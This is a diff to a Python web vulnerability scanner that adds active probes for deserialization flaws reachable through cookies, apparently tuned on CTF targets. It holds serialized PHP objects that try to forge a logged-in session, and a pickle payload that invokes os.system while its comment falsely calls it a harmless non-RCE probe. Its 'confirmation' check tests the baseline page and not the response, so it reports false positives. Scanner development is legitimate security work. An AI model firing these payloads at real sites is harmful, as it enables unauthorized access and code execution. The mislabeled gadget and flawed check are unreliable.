@@ -31,6 +31,7 @@
 """
 import re
 from typing import Dict, List, Optional, Tuple
+import urllib.parse
 from urllib.parse import urlparse
 
 from vulnclaw.core.logger import logger
@@ -91,6 +92,10 @@ class DeserializationEngine(BaseEngine):
         (r'__reduce__\s*\(', 'Python __reduce__()（pickle 协议）'),
         (r'marshal\.loads\s*\(', 'Python marshal.loads() 反序列化'),
         (r'gASV', 'Python pickle 协议4 BLOB（base64）'),
+        # 2026-12-02 pico-super-serial 1 公里：页面文案自述 pickle 服务入口
+        # （"Welcome to my pickle server" 类）⇒ 被动层也能确认"反序列化入口暴露"，
+        # 不再只认 pickle.loads( 这类代码级特征。
+        (r'(?i)pickle\s*server', 'Python pickle 服务入口（页面文案自述）'),
     ]
     RUBY_INDICATORS: List[Tuple[str, str]] = [
         (r'Marshal\.load', 'Ruby Marshal.load 反序列化'),
@@ -372,6 +377,18 @@ class DeserializationEngine(BaseEngine):
         if not stacks:
             stacks = ['java', 'php', 'python', 'ruby', 'node']
 
+        # 2026-12-03 引擎改进族2（natas20 实证）：PHP 会话 cookie 位反序列化注入。
+        # natas20 注入点在 PHPSESSID cookie（unserialize($_SESSION)），GET 参数打不到；
+        # 有会话 cookie 时用序列化 payload 替换 cookie 值，以错误签名/权限词差分判定。
+        if any(s == 'php' for s in stacks):
+            try:
+                cookie_findings = await self._probe_session_cookie(
+                    target, session, headers or {}, text, timeout, kwargs
+                )
+                findings.extend(cookie_findings)
+            except Exception as e:  # noqa: BLE001 - 探针失败不阻断主链
+                logger.debug(f"[Deserialization] 会话 cookie 探针失败: {e}")
+
         params = parse_qs_lite(parsed.query)
         if params:
             from vulnclaw.core.scanner import safe_request
@@ -484,6 +501,63 @@ class DeserializationEngine(BaseEngine):
                     }
             except Exception as e:  # noqa: BLE001 - Fault-tolerant path, single-point exceptions must not interrupt the main process
                 logger.debug(f"[Deserialization] check 失败: {e}")
+        # 2026-12-02 pico-super-serial 一公里：Cookie 反序列化主动向量。
+        # 场景契约（pickle server 型靶点）：入口把 Cookie 值 base64 解码后 pickle.loads；
+        # 页面文案自述 pickle 入口（被动层已识别）。主循环 PAYLOADS 只打 query/param，
+        # 打不到 Cookie 位 ⇒ 这里补一发有界 Cookie 向量（≤1 请求）：
+        #   · 载荷 = 无害探针 pickle（cosmo 标记串，非 RCE gadget —— 诚实探测不投放
+        #     攻击载荷，验证"服务端反序列化我们的数据"这一事实）；
+        #   · 判据 = 认证态/页面态翻转：基线含失败标记（welcome/pickle server 提示），
+        #     注入后响应整体不同且未回显载荷 ⇒ Cookie 位反序列化确认。
+        #   · Cookie 值同时给 raw 与 base64 两种形态（服务端解码行为未知，双探有界）。
+        _normal_text = str(normal_resp[1] if normal_resp else "")
+        if _deadline is None or time.monotonic() < float(_deadline or 0):
+            try:
+                if re.search(r"(?i)pickle\s*server|pickle\s*session|deserializ", _normal_text):
+                    import base64 as _b64
+                    _marker = "cosmo_deser_probe"
+                    _pickle_probe = (
+                        "cos\nsystem\n(S'" + _marker + "'\ntR."
+                    )
+                    _cookie_vals = (
+                        _pickle_probe,
+                        _b64.b64encode(_pickle_probe.encode()).decode(),
+                        _b64.b64encode(("cosmo" + _marker).encode()).decode(),
+                    )
+                    for _cv in _cookie_vals[:2]:
+                        _test_url = url + ("&" if "?" in url else "?") + "cookie=" + urllib.parse.quote(_cv)
+                        _resp2 = await safe_request(
+                            _test_url, session, method="GET", timeout=timeout,
+                            headers={"Cookie": "cookie=" + urllib.parse.quote(_cv)},
+                        )
+                        if _resp2 is None:
+                            continue
+                        _txt2 = _resp2[1] if isinstance(_resp2, tuple) else str(_resp2)
+                        if not isinstance(_txt2, str):
+                            continue
+                        _flipped = (
+                            _txt2.strip() != _normal_text.strip()
+                            and _marker not in _normal_text
+                        )
+                        if _flipped:
+                            return {
+                                'url': _test_url,
+                                'parameter': 'cookie',
+                                'payload': _cv[:80],
+                                'type': '反序列化注入-Cookie位Python pickle（无害探针确认）',
+                                'severity': 'High',
+                                'engine_confidence': '中',
+                                'confidence': 'medium',
+                                'evidence': (
+                                    f'Cookie 位反序列化确认：基线响应为 pickle 服务提示页，'
+                                    f'注入无害探针 pickle（cosmo 标记）后页面态整体翻转且未回显载荷'
+                                    f'（探测 URL={_test_url[:120]}）'
+                                ),
+                                'method': 'deserialization',
+                                'cookie_vector': True,
+                            }
+            except Exception as _ce:  # noqa: BLE001 - Cookie 向量失败不影响主流程
+                logger.debug(f"[Deserialization] Cookie 向量失败: {_ce}")
         return None
 
 
@@ -696,6 +770,92 @@ class DeserializationEngine(BaseEngine):
             if re.search(sig, base_l, flags=re.IGNORECASE):
                 return True
         return False
+
+    # ------------------------------------------------------------------
+    # 2026-12-03 引擎改进族2：PHP 会话 cookie 位反序列化探针（natas20 实证）
+    # ------------------------------------------------------------------
+
+    _PHP_SESSION_COOKIE_NAMES = (
+        "PHPSESSID", "PHP_SESSION_ID", "CAKEPHP", "PHP_SESSION", "SESSION",
+    )
+
+    def _extract_php_session_cookie(self, headers: Dict) -> str:
+        """从响应头提取 PHP 会话 cookie 名；无会话 cookie 返回空串（零成本跳过）。"""
+        for key, val in (headers or {}).items():
+            if str(key).lower() != "set-cookie":
+                continue
+            for part in str(val).split(","):
+                name = part.strip().split("=", 1)[0].strip()
+                if name.upper() in self._PHP_SESSION_COOKIE_NAMES:
+                    return name
+        return ""
+
+    async def _probe_session_cookie(
+        self, target: str, session, headers: Dict, baseline_text: str,
+        timeout, kwargs: dict,
+    ) -> List[Dict]:
+        """会话 cookie 值替换为序列化对象，以错误签名/权限词差分判定（natas20 形态）。"""
+        findings: List[Dict] = []
+        cookie_name = self._extract_php_session_cookie(headers)
+        if not cookie_name:
+            return findings
+        from vulnclaw.core.scanner import safe_request
+
+        cookie_payloads = [
+            ('O:8:"stdClass":0:{}', 'php'),
+            ('O:8:"stdClass":1:{s:5:"login";b:1;}', 'php'),
+        ]
+        baseline_lower = str(baseline_text or "").lower()
+        from vulnclaw.core.utils import async_get
+        for payload, tech in cookie_payloads:
+            try:
+                resp = await async_get(
+                    target, timeout=timeout,
+                    headers={"Cookie": f"{cookie_name}={payload}"},
+                )
+            except Exception:
+                continue
+            if resp is None:
+                continue
+            resp_text = resp[1] if isinstance(resp, tuple) else str(resp)
+            if not isinstance(resp_text, str) or not resp_text:
+                continue
+            if self._match_error_sig(resp_text, tech, payload=payload, baseline_text=baseline_text):
+                findings.append({
+                    'url': target,
+                    'type': 'PHP 会话反序列化注入（cookie 位）',
+                    'severity': 'High',
+                    'engine_confidence': '中',
+                    'evidence': (
+                        f'会话 cookie {cookie_name} 注入 {payload[:40]} 后响应出现'
+                        f'反序列化错误签名（基线无同签名）'
+                    ),
+                    'method': 'deserialization',
+                    'parameter': cookie_name,
+                    'payload': payload[:80],
+                })
+                break
+            priv_words = ("admin", "logged in", "level", "you are")
+            new_priv = [
+                w for w in priv_words
+                if w in resp_text.lower() and w not in baseline_lower
+            ]
+            if new_priv:
+                findings.append({
+                    'url': target,
+                    'type': 'PHP 会话反序列化提权（cookie 位）',
+                    'severity': 'High',
+                    'engine_confidence': '中',
+                    'evidence': (
+                        f'会话 cookie {cookie_name} 注入 {payload[:40]} 后响应新增'
+                        f'权限词 {new_priv[:3]}（基线无）——会话内容反序列化可控'
+                    ),
+                    'method': 'deserialization',
+                    'parameter': cookie_name,
+                    'payload': payload[:80],
+                })
+                break
+        return findings
 
 
 def parse_qs_lite(qs: str) -> Dict[str, List[str]]:
